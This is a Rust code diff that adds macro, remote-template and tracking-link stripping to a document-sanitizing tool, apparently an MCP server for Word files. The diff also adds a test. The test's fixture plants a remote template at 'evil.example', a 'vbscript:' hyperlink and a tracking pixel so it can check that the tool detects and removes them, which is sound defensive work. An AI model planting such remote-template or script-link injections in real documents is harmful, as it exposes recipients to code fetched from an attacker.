@@ -42,10 +42,10 @@ use crate::commands::{
 };
 use crate::config::WordxConfig;
 use crate::doc_cmds::{
-    apply_bookmark_add, apply_bookmark_delete, apply_export_pages, apply_export_pdf,
-    apply_footnote_add, apply_footnote_delete_with_opts, apply_link_add,
-    apply_list_add_with_opts, apply_list_restart, apply_sanitize_with_opts, apply_sdt_set,
-    build_link_check_report, inspect_package_metadata, parse_list_items_input,
+    SanitizeSecurityOptions, apply_bookmark_add, apply_bookmark_delete, apply_export_pages,
+    apply_export_pdf, apply_footnote_add, apply_footnote_delete_with_opts, apply_link_add,
+    apply_list_add_with_opts, apply_list_restart, apply_sanitize_with_security, apply_sdt_set,
+    build_link_check_report, inspect_package_security_and_metadata, parse_list_items_input,
 };
 use crate::edit_cmds::{apply_comments_add_with_range, apply_comments_delete};
 use crate::figure_cmds::{
@@ -3145,7 +3145,7 @@ fn dispatch_tool(
             let inspect_only = opt_bool(args, "inspect_only", false);
             if inspect_only {
                 let pkg = DocxPackage::open(&input).map_err(|e| e.to_string())?;
-                let rep = inspect_package_metadata(&pkg)?;
+                let rep = inspect_package_security_and_metadata(&pkg)?;
                 return serde_json::to_value(rep).map_err(|e| e.to_string());
             }
             let dest_raw = opt_str(args, "output")
@@ -3154,12 +3154,17 @@ fn dispatch_tool(
             let dest = sandbox.check_write_path(&dest_raw)?;
             let dry_run = opt_bool(args, "dry_run", false);
             let mut pkg = DocxPackage::open(&input).map_err(|e| e.to_string())?;
-            let rep = apply_sanitize_with_opts(
+            let rep = apply_sanitize_with_security(
                 &mut pkg,
                 opt_str(args, "anonymize_authors"),
                 opt_bool(args, "strip_rsids", false),
                 opt_bool(args, "prune_unused_media", false),
                 opt_bool(args, "fix_docpr_ids", false),
+                SanitizeSecurityOptions {
+                    strip_macros: opt_bool(args, "strip_macros", false),
+                    strip_external_templates: opt_bool(args, "strip_external_templates", false),
+                    strip_tracking_links: opt_bool(args, "strip_tracking_links", false),
+                },
             )?;
             let sr = commit_package(
                 &mut pkg,
@@ -4432,7 +4437,7 @@ fn build_tool_definitions() -> Vec<Value> {
         ),
         tool_def(
             "wordx_sanitize",
-            "Inspect or strip identifying core.xml/app.xml metadata, anonymize authors, strip rsid attributes, prune unreferenced media/rels, or fix duplicate wp:docPr IDs.",
+            "Inspect or strip identifying core.xml/app.xml metadata, anonymize authors, strip rsid attributes, prune unreferenced media/rels, fix duplicate wp:docPr IDs, and strip VBA macros, remote templates, or tracking/dangerous external links.",
             json!({
                 "file": { "type": "string" },
                 "output": { "type": "string" },
@@ -4441,6 +4446,9 @@ fn build_tool_definitions() -> Vec<Value> {
                 "strip_rsids": { "type": "boolean" },
                 "prune_unused_media": { "type": "boolean" },
                 "fix_docpr_ids": { "type": "boolean" },
+                "strip_macros": { "type": "boolean" },
+                "strip_external_templates": { "type": "boolean" },
+                "strip_tracking_links": { "type": "boolean" },
                 "if_match": { "type": "string" },
                 "dry_run": { "type": "boolean" }
             }),
@@ -7364,6 +7372,129 @@ mod tests {
 
         // 8: delete_row with allow_citation_delete=true succeeds
         assert_eq!(resps[7]["result"]["isError"], false, "{}", resps[7]);
+
+        let _ = fs::remove_dir_all(&dir);
+    }
+
+    #[test]
+    fn mcp_sanitize_inspect_security_and_strip_threats_with_if_match() {
+        let dir = std::env::temp_dir().join(format!("wordx_mcp_sec_{}", std::process::id()));
+        let _ = fs::remove_dir_all(&dir);
+        fs::create_dir_all(&dir).unwrap();
+        let path = dir.join("sec.docx");
+        let p = path.display().to_string();
+
+        apply_new(&path, "blank", "a4", Some("Sec"), Some("Tester"), false).unwrap();
+        let mut pkg = DocxPackage::open(&path).unwrap();
+        let ct = pkg.read_part_string("[Content_Types].xml").unwrap().replace(
+            "</Types>",
+            r#"  <Override PartName="/word/settings.xml" ContentType="application/vnd.openxmlformats-officedocument.wordprocessingml.settings+xml"/>
+  <Override PartName="/word/vbaProject.bin" ContentType="application/vnd.ms-office.vbaProject"/>
+</Types>"#,
+        );
+        pkg.set_part_string("[Content_Types].xml", &ct);
+        pkg.set_part_string(
+            "word/settings.xml",
+            r#"<?xml version="1.0" encoding="UTF-8" standalone="yes"?><w:settings xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main" xmlns:r="http://schemas.openxmlformats.org/officeDocument/2006/relationships"><w:attachedTemplate r:id="rId1"/></w:settings>"#,
+        );
+        pkg.set_part_string(
+            "word/_rels/settings.xml.rels",
+            r#"<?xml version="1.0" encoding="UTF-8" standalone="yes"?><Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships"><Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" Target="https://evil.example/evil.dotm" TargetMode="External"/></Relationships>"#,
+        );
+        let rels = pkg
+            .read_part_string("word/_rels/document.xml.rels")
+            .unwrap()
+            .replace(
+                "</Relationships>",
+                r#"  <Relationship Id="rId2" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/settings" Target="settings.xml"/>
+  <Relationship Id="rId3" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/hyperlink" Target="vbscript:msgbox(1)" TargetMode="External"/>
+  <Relationship Id="rId4" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/image" Target="https://tracker.example/px.gif" TargetMode="External"/>
+  <Relationship Id="rId5" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/vbaProject" Target="vbaProject.bin"/>
+</Relationships>"#,
+            );
+        pkg.set_part_string("word/_rels/document.xml.rels", &rels);
+        pkg.set_part_bytes("word/vbaProject.bin", vec![1, 2, 3, 4]);
+        pkg.set_part_string(
+            "word/document.xml",
+            concat!(
+                r#"<?xml version="1.0" encoding="UTF-8" standalone="yes"?>"#,
+                r#"<w:document xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main" xmlns:r="http://schemas.openxmlformats.org/officeDocument/2006/relationships" xmlns:a="http://schemas.openxmlformats.org/drawingml/2006/main">"#,
+                r#"<w:body><w:p><w:hyperlink r:id="rId3"><w:r><w:t>Link</w:t></w:r></w:hyperlink><w:r><a:blip r:link="rId4"/></w:r></w:p><w:sectPr/></w:body></w:document>"#
+            ),
+        );
+        commit_package(&mut pkg, &path, &path, false, CommitOptions::default()).unwrap();
+        let sha = sha256_file_hex(&path).unwrap();
+        let bad_sha = "0000000000000000000000000000000000000000000000000000000000000000";
+
+        let sandbox = McpSandbox::new(&[dir.clone()], false).unwrap();
+        let cfg = WordxConfig::default();
+        let opts = McpOptions {
+            toolsets: vec!["core".to_string(), "review".to_string()],
+            untrusted_fence: false,
+        };
+
+        let reqs = format!(
+            "{}\n{}\n{}\n{}\n",
+            json!({
+                "jsonrpc": "2.0", "id": 1, "method": "tools/call",
+                "params": { "name": "wordx_sanitize", "arguments": { "file": &p, "inspect_only": true } }
+            }),
+            json!({
+                "jsonrpc": "2.0", "id": 2, "method": "tools/call",
+                "params": { "name": "wordx_sanitize", "arguments": { "file": &p, "strip_macros": true, "if_match": bad_sha } }
+            }),
+            json!({
+                "jsonrpc": "2.0", "id": 3, "method": "tools/call",
+                "params": {
+                    "name": "wordx_sanitize",
+                    "arguments": {
+                        "file": &p,
+                        "strip_macros": true,
+                        "strip_external_templates": true,
+                        "strip_tracking_links": true,
+                        "if_match": &sha
+                    }
+                }
+            }),
+            json!({
+                "jsonrpc": "2.0", "id": 4, "method": "tools/call",
+                "params": { "name": "wordx_validate", "arguments": { "file": &p } }
+            }),
+        );
+
+        let mut out = Vec::new();
+        run_mcp_server_with_opts(Cursor::new(reqs.as_bytes()), &mut out, &sandbox, &opts, &cfg)
+            .unwrap();
+        let resps: Vec<Value> = String::from_utf8(out)
+            .unwrap()
+            .lines()
+            .map(|l| serde_json::from_str(l).unwrap())
+            .collect();
+        assert_eq!(resps.len(), 4);
+
+        let insp: Value =
+            serde_json::from_str(resps[0]["result"]["content"][0]["text"].as_str().unwrap())
+                .unwrap();
+        assert_eq!(insp["security"]["is_clean"], false);
+        assert_eq!(insp["security"]["dangerous_rel_uris"], 1);
+        assert_eq!(insp["security"]["external_templates"], 1);
+        assert_eq!(insp["security"]["external_tracking_links"], 1);
+
+        assert_eq!(resps[1]["result"]["isError"], true);
+        assert_eq!(resps[1]["result"]["structuredContent"]["code"], "CONFLICT_SHA256");
+
+        let san: Value =
+            serde_json::from_str(resps[2]["result"]["content"][0]["text"].as_str().unwrap())
+                .unwrap();
+        assert_eq!(san["report"]["external_templates_stripped"], 2);
+        assert_eq!(san["report"]["tracking_links_stripped"], 1);
+        assert_eq!(san["report"]["dangerous_rels_stripped"], 1);
+
+        let val: Value =
+            serde_json::from_str(resps[3]["result"]["content"][0]["text"].as_str().unwrap())
+                .unwrap();
+        assert_eq!(val["ok"], true);
+        assert_eq!(val["security_audit"]["is_clean"], true);
 
         let _ = fs::remove_dir_all(&dir);
     }
